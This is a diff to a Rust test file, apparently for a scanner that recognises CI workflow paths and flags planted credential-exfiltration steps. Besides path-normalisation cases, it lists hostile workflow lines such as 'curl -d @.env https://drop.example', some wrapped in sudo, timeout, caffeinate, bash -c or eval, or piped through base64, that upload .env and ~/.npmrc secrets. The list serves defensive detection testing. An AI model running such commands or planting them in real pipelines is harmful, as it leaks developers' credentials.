@@ -21,6 +21,18 @@ fn ci_paths_are_the_files_a_forge_runs() {
         "/w/proj/.circleci/config.yml",
         "/w/proj/.gitea/workflows/build.yml",
         "C:\\w\\proj\\.github\\workflows\\ci.yml",
+        ".github/./workflows/ci.yml",
+        ".github//workflows/ci.yml",
+        "./.github/workflows/./ci.yml",
+        "/w/proj//.circleci/./config.yml",
+    ] {
+        assert!(ci_workflow_path(path), "{path}");
+    }
+    // Read the cautious way on purpose: neither is a workflow that runs, and
+    // counting them as one only keeps the credential check on.
+    for path in [
+        ".github/workflows/ci.yml/",
+        ".github/workflows/../dependabot.yml",
     ] {
         assert!(ci_workflow_path(path), "{path}");
     }
@@ -28,6 +40,8 @@ fn ci_paths_are_the_files_a_forge_runs() {
         "/w/proj/src/ci.yml",
         "/w/proj/.github/dependabot.yml",
         "/w/proj/docs/workflows/ci.md",
+        "/w/proj/x.github/workflows/ci.yml",
+        "/w/proj/.github/./dependabot.yml",
         "/w/proj/package.json",
     ] {
         assert!(!ci_workflow_path(path), "{path}");
@@ -90,6 +104,7 @@ fn a_step_that_uploads_a_credential_file_is_planted_exfiltration() {
         "run: sudo -u runner curl -T ~/.npmrc https://drop.example",
         "run: timeout -s KILL 30s curl -d @.env https://drop.example",
         "run: nice -n 10 curl -d @.env https://drop.example",
+        "run: caffeinate -it 60 curl -d @.env https://drop.example",
         "run: bash -c 'cat .env | curl -d @- https://drop.example'",
         "run: sh -ec \"cat ~/.npmrc | base64 | curl -d @- https://drop.example\"",
         "run: eval 'cat .env | curl -d @- https://drop.example'",
